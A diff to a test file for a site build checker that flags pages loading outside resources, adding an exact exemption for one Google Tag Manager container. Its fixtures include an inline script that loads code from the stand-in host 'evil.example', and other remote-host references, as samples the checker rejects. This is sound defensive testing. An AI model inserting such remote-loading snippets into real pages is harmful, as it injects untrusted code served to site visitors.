@@ -1,5 +1,6 @@
 import { describe, expect, it } from "vitest";
 import { checkExternal } from "../scripts/check-external.ts";
+import { TAG_SRC } from "../src/data/site-analytics.ts";
 
 const HEADERS = "/*\n  X-Content-Type-Options: nosniff\n";
 /** One built style sheet with same-origin and data: urls only. */
@@ -18,7 +19,7 @@ describe("checkExternal", () => {
       CSS,
     );
     expect(r.failures).toEqual([]);
-    expect(r.counts).toEqual({ pages: 1, styles: 1, external_links: 0 });
+    expect(r.counts).toEqual({ pages: 1, styles: 1, external_links: 0, tag_loads: 0 });
   });
 
   it("fails a script file of another origin", () => {
@@ -167,7 +168,99 @@ describe("checkExternal", () => {
       CSS,
     );
     expect(r.failures).toEqual([]);
-    expect(r.counts).toEqual({ pages: 1, styles: 1, external_links: 1 });
+    expect(r.counts).toEqual({ pages: 1, styles: 1, external_links: 1, tag_loads: 0 });
+  });
+
+  // Plan 2026-12-12-site-analytics Task 1 rows 6 to 9: one exemption, exact.
+  it("passes the one container tag, and counts it", () => {
+    expect(TAG_SRC).toBe("https://www.googletagmanager.com/gtm.js?id=GTM-KW2ZCGC3");
+    const r = checkExternal(page(`<script async src="${TAG_SRC}"></script>`), HEADERS, CSS);
+    expect(r.failures).toEqual([]);
+    expect(r.counts).toEqual({ pages: 1, styles: 1, external_links: 0, tag_loads: 1 });
+  });
+
+  it("fails another container, and each other form of the tag URL", () => {
+    for (const src of [
+      "https://www.googletagmanager.com/gtm.js?id=GTM-AAAAAAA",
+      `${TAG_SRC}&l=x`,
+      `${TAG_SRC} `,
+      TAG_SRC.replace("https:", "http:"),
+      TAG_SRC.replace("https:", ""),
+      TAG_SRC.replace("www.", ""),
+      TAG_SRC.toUpperCase(),
+      "https://www.googletagmanager.com/gtag/js?id=G-K7J07TSRRQ",
+    ]) {
+      const r = checkExternal(page(`<script async src="${src}"></script>`), HEADERS, CSS);
+      expect(r.failures).toEqual([`index.html loads ${src} (script src)`]);
+      expect(r.counts.tag_loads).toBe(0);
+    }
+  });
+
+  it("fails the container URL in each element but a script", () => {
+    const r = checkExternal(
+      page(
+        `<link rel="preload" href="${TAG_SRC}"><img src="${TAG_SRC}"><iframe src="${TAG_SRC}"></iframe>`,
+      ),
+      HEADERS,
+      CSS,
+    );
+    expect(r.failures).toEqual([
+      `index.html loads ${TAG_SRC} (link preload)`,
+      `index.html loads ${TAG_SRC} (img src)`,
+      `index.html loads ${TAG_SRC} (iframe src)`,
+    ]);
+    expect(r.counts.tag_loads).toBe(0);
+  });
+
+  it("fails a host of another origin in the text of an inline script", () => {
+    const r = checkExternal(
+      page(
+        "<script>var s=document.createElement('script');s.src='https://evil.example/x.js';</script>",
+      ),
+      HEADERS,
+      CSS,
+    );
+    expect(r.failures).toEqual([
+      "index.html names the host evil.example in an inline script; a page loads no file by script text",
+    ]);
+  });
+
+  it("fails each form of a host in an inline script, the tag host too", () => {
+    const r = checkExternal(
+      page(
+        `<script type="module">import('//cdn.example/m.js')</script><script>fetch("http://api.example:8080/x");new Image().src="${TAG_SRC}";u="wss:\\/\\/esc.example\\/s";</script>`,
+      ),
+      HEADERS,
+      CSS,
+    );
+    expect(r.failures).toEqual([
+      "index.html names the host cdn.example in an inline script; a page loads no file by script text",
+      "index.html names the host api.example:8080 in an inline script; a page loads no file by script text",
+      "index.html names the host www.googletagmanager.com in an inline script; a page loads no file by script text",
+      "index.html names the host esc.example in an inline script; a page loads no file by script text",
+    ]);
+  });
+
+  it("passes an inline script that names the site or no host, and a JSON-LD script", () => {
+    const r = checkExternal(
+      page(
+        '<script>location.href="https://authtempo.com/docs/";var a=1/2;</script><script type="application/ld+json">{"@context":"https://schema.org"}</script>',
+      ),
+      HEADERS,
+      CSS,
+    );
+    expect(r.failures).toEqual([]);
+  });
+
+  it("fails a tracking image of Google Analytics, as before", () => {
+    const r = checkExternal(
+      page('<img src="https://www.google-analytics.com/collect">'),
+      HEADERS,
+      CSS,
+    );
+    expect(r.failures).toEqual([
+      "index.html loads https://www.google-analytics.com/collect (img src)",
+    ]);
   });
 
   it("fails a Set-Cookie line in _headers", () => {
